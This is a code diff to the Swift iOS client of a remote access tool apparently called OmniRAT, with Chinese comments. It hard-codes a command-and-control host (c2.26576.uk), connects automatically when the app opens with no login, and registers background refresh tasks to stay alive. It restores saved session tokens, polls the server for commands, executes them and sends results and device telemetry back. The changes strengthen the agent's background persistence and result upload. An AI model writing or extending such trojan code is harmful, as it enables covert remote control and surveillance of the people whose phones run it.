@@ -2,6 +2,8 @@ import Foundation
 import UIKit
 import BackgroundTasks
 
+private let agentRefreshTaskId = "com.omnirat.agent.refresh"
+
 struct HttpError: LocalizedError {
     let code: Int
     var errorDescription: String? { "HTTP \(code)" }
@@ -9,7 +11,7 @@ struct HttpError: LocalizedError {
 
 @MainActor
 final class Agent: ObservableObject {
-    static let refreshTaskId = "com.omnirat.agent.refresh"
+    static let shared = Agent()
 
     @Published var c2: String {
         didSet { UserDefaults.standard.set(c2, forKey: "agent.c2") }
@@ -27,30 +29,61 @@ final class Agent: ObservableObject {
     private var deviceToken = ""
     private var pending: [[String: Any]] = []
     private var backoffSeconds: UInt64 = 2
+    private var autoStarted = false
 
     init() {
-        c2 = UserDefaults.standard.string(forKey: "agent.c2") ?? "https://c2.26576.uk"
-        token = UserDefaults.standard.string(forKey: "agent.token") ?? "demo"
-        BGTaskScheduler.shared.register(forTaskWithIdentifier: Agent.refreshTaskId, using: nil) { [weak self] bgTask in
+        let d = UserDefaults.standard
+        let savedC2 = d.string(forKey: "agent.c2") ?? "https://c2.26576.uk"
+        c2 = savedC2
+        token = d.string(forKey: "agent.token") ?? "demo"
+        restoreSession(base: savedC2.trimmingCharacters(in: CharacterSet(charactersIn: "/")))
+    }
+
+    /// 在 App.init 中调用: BGTaskScheduler 必须在应用启动完成前注册。
+    nonisolated static func registerBackgroundTask() {
+        BGTaskScheduler.shared.register(forTaskWithIdentifier: agentRefreshTaskId, using: nil) { bgTask in
             guard let refresh = bgTask as? BGAppRefreshTask else {
                 bgTask.setTaskCompleted(success: false)
                 return
             }
             Task { @MainActor in
-                guard let self = self else {
-                    refresh.setTaskCompleted(success: false)
-                    return
-                }
-                self.scheduleRefresh()
-                let work = Task { await self.backgroundTick() }
+                let agent = Agent.shared
+                agent.scheduleRefresh()
+                let work = Task { await agent.backgroundTick() }
                 refresh.expirationHandler = { work.cancel() }
                 await work.value
-                refresh.setTaskCompleted(success: true)
+                refresh.setTaskCompleted(success: !work.isCancelled)
             }
         }
     }
 
-    private var autoStarted = false
+    /// 会话令牌恢复: 上次 checkin 的 device_id / device_token 仍在且 C2 未变时直接续用。
+    private func restoreSession(base: String) {
+        let d = UserDefaults.standard
+        if d.string(forKey: "agent.sc2") == base,
+           let sid = d.string(forKey: "agent.sid"), !sid.isEmpty,
+           let stok = d.string(forKey: "agent.stoken"), !stok.isEmpty {
+            deviceId = sid
+            deviceToken = stok
+        } else {
+            deviceId = ""
+            deviceToken = ""
+        }
+    }
+
+    private func saveSession(_ base: String) {
+        let d = UserDefaults.standard
+        d.set(deviceId, forKey: "agent.sid")
+        d.set(deviceToken, forKey: "agent.stoken")
+        d.set(base, forKey: "agent.sc2")
+    }
+
+    private func clearSession() {
+        let d = UserDefaults.standard
+        d.removeObject(forKey: "agent.sid")
+        d.removeObject(forKey: "agent.stoken")
+        d.removeObject(forKey: "agent.sc2")
+    }
 
     /// 打开 App 即自动上线 (无需登录/填写, 与 Android 被控端一致)。
     func autoStart() {
@@ -71,17 +104,7 @@ final class Agent: ObservableObject {
         status = "正在连接 " + c2
         let base = c2.trimmingCharacters(in: CharacterSet(charactersIn: "/"))
         let tok = token
-        // 会话令牌恢复: 上次 checkin 的 device_id / device_token 仍在且 C2 未变时直接续用
-        let d = UserDefaults.standard
-        if d.string(forKey: "agent.sc2") == base,
-           let sid = d.string(forKey: "agent.sid"), !sid.isEmpty,
-           let stok = d.string(forKey: "agent.stoken"), !stok.isEmpty {
-            deviceId = sid
-            deviceToken = stok
-        } else {
-            deviceId = ""
-            deviceToken = ""
-        }
+        restoreSession(base: base)
         pending = []
         // 系统级保活: 交给 BGTaskScheduler 定期唤醒 (不自建守护循环)
         scheduleRefresh()
@@ -95,25 +118,9 @@ final class Agent: ObservableObject {
         task = nil
         running = false
         phase = "stopped"
-        deviceId = ""
-        deviceToken = ""
         pending = []
         backoffSeconds = 2
         status = "已停止"
-    }
-
-    private func saveSession(_ base: String) {
-        let d = UserDefaults.standard
-        d.set(deviceId, forKey: "agent.sid")
-        d.set(deviceToken, forKey: "agent.stoken")
-        d.set(base, forKey: "agent.sc2")
-    }
-
-    private func clearSession() {
-        let d = UserDefaults.standard
-        d.removeObject(forKey: "agent.sid")
-        d.removeObject(forKey: "agent.stoken")
-        d.removeObject(forKey: "agent.sc2")
     }
 
     /// 心跳 + 重连状态机: connecting -> online <-> reconnecting -> stopped (指数退避 + 抖动 2s..30s)。
@@ -138,11 +145,12 @@ final class Agent: ObservableObject {
                     scheduleRefresh()
                     continue
                 }
+                let outgoing = pending
+                pending = []
                 let body: [String: Any] = [
-                    "device_id": deviceId, "device_token": deviceToken, "results": pending,
+                    "device_id": deviceId, "device_token": deviceToken, "results": outgoing,
                     "telemetry": Ops.telemetry(), "wait": 15,
                 ]
-                pending = []
                 let res = try await post(base + "/api/v1/poll", body, timeout: 40)
                 backoffSeconds = 2
                 phase = "online"
@@ -168,15 +176,16 @@ final class Agent: ObservableObject {
     }
 
     func scheduleRefresh() {
-        let req = BGAppRefreshTaskRequest(identifier: Agent.refreshTaskId)
+        let req = BGAppRefreshTaskRequest(identifier: agentRefreshTaskId)
         req.earliestBeginDate = Date(timeIntervalSinceNow: 15 * 60)
         try? BGTaskScheduler.shared.submit(req)
     }
 
-    /// BGAppRefreshTask 唤醒后执行一次短心跳 (wait=0 的 poll), 处理积压指令。
+    /// BGAppRefreshTask 唤醒后执行一次短心跳 (wait=0 的 poll), 处理积压指令并立即回传结果。
     func backgroundTick() async {
         let base = c2.trimmingCharacters(in: CharacterSet(charactersIn: "/"))
         let tok = token
+        if deviceId.isEmpty { restoreSession(base: base) }
         do {
             if deviceId.isEmpty {
                 var body = Ops.deviceSummary()
@@ -192,13 +201,15 @@ final class Agent: ObservableObject {
                 saveSession(base)
                 lastResult = "后台心跳: checkin " + (deviceId.isEmpty ? "失败" : "OK")
             } else {
+                let outgoing = pending
+                pending = []
                 let body: [String: Any] = [
-                    "device_id": deviceId, "device_token": deviceToken, "results": pending,
+                    "device_id": deviceId, "device_token": deviceToken, "results": outgoing,
                     "telemetry": Ops.telemetry(), "wait": 0,
                 ]
-                pending = []
                 let res = try await post(base + "/api/v1/poll", body, timeout: 20)
                 await runCommands(res)
+                await flushResults(base: base)
                 lastResult = "后台心跳: poll OK"
             }
         } catch {
@@ -212,9 +223,21 @@ final class Agent: ObservableObject {
         }
     }
 
+    /// 后台只有一个短窗口: 执行完指令后立刻把结果随下一次 wait=0 poll 回传。
+    private func flushResults(base: String) async {
+        guard !deviceId.isEmpty, !pending.isEmpty else { return }
+        let outgoing = pending
+        pending = []
+        let body: [String: Any] = [
+            "device_id": deviceId, "device_token": deviceToken, "results": outgoing, "wait": 0,
+        ]
+        _ = try? await post(base + "/api/v1/poll", body, timeout: 15)
+    }
+
     private func runCommands(_ res: [String: Any]) async {
         let cmds = res["commands"] as? [[String: Any]] ?? []
         for c in cmds {
+            if Task.isCancelled { break }
             let op = c["op"] as? String ?? ""
             let args = c["args"] as? [String: Any] ?? [:]
             var r = await Ops.execute(op: op, args: args)
